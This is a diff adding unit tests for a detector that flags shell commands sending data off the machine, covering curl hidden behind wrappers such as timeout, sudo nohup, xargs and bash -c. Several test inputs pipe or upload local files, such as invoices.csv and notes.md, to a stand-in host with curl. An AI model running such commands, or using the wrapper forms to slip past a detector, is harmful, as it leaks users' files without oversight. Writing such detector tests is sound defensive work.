@@ -23,6 +23,18 @@ describe("sending off the machine", () => {
     expect(sends("wget", "-O", "page.html", "https://example.com")).toBe(false);
   });
 
+  test("behind another program, a word of the shell's, and in a line in a line too", () => {
+    const post = "curl -d a=b https://x.example/y";
+    for (const line of [`timeout 60 ${post}`, `env A=b ${post}`, `sudo nohup ${post}`, `echo a | xargs ${post}`, `if ${post}; then ls; fi`, `while ! ${post}; do sleep 1; done`, `time ${post}`, `exec ${post}`, `bash -c '${post}'`, `timeout 9 sh -c 'cd a && ${post}'`]) {
+      const argv = ["bash", "-lc", line];
+      expect({ line, sends: sendsOverNetwork(argv) !== null, to: sendDestinations(argv) }).toEqual({ line, sends: true, to: ["host:x.example"] });
+    }
+    expect(sendDestinations(["timeout", "60", "git", "push", "origin", "main"])).toEqual(["git:origin"]);
+    for (const line of ["timeout 60 curl https://x.example/y", "if curl -s https://x.example; then ls; fi", "echo 'timeout 5 curl -d a https://x.example'"]) {
+      expect({ line, sends: sendsOverNetwork(["bash", "-lc", line]) }).toEqual({ line, sends: null });
+    }
+  });
+
   test("curl's short options with their value attached, or last in a cluster — each spelling (0.8.1)", () => {
     expect(sends("curl", "-d@notes.md", "https://x.example")).toBe(true);
     expect(sends("curl", "-sd", "@notes.md", "https://x.example")).toBe(true);
@@ -79,6 +91,23 @@ describe("sending off the machine", () => {
   test("inside a shell line, any segment that sends — and the words say which", () => {
     expect(sendsOverNetwork(["sh", "-c", "cat invoices.csv | curl -d @- https://x.example"])).toContain("curl -d @- https://x.example");
     expect(sends("bash", "-lc", "ls && git status")).toBe(false);
+  });
+});
+
+describe("a word every object has by itself", () => {
+  const CLASS = "cat > store.ts <<'EOF'\nexport class Store {\n  constructor(private readonly at: string) {}\n  toString() { return this.at; }\n  valueOf() { return 1; }\n}\nEOF";
+
+  test("is no program that sends: a class is written to a file", () => {
+    expect(sendsOverNetwork(["bash", "-lc", CLASS])).toBeNull();
+    expect(sendDestinations(["bash", "-lc", CLASS])).toBeNull();
+  });
+
+  test("nor is any other of them, with words after it or without", () => {
+    for (const name of Object.getOwnPropertyNames(Object.prototype)) {
+      for (const argv of [[name], [name, "a", "b"]]) expect([argv, sendsOverNetwork(argv), sendDestinations(argv)]).toEqual([argv, null, null]);
+    }
+    // Beside one, what does send is still told.
+    expect(sendDestinations(["bash", "-lc", `${CLASS}\ncurl -d @store.ts https://x.example/in`])).toEqual(["host:x.example"]);
   });
 });
 
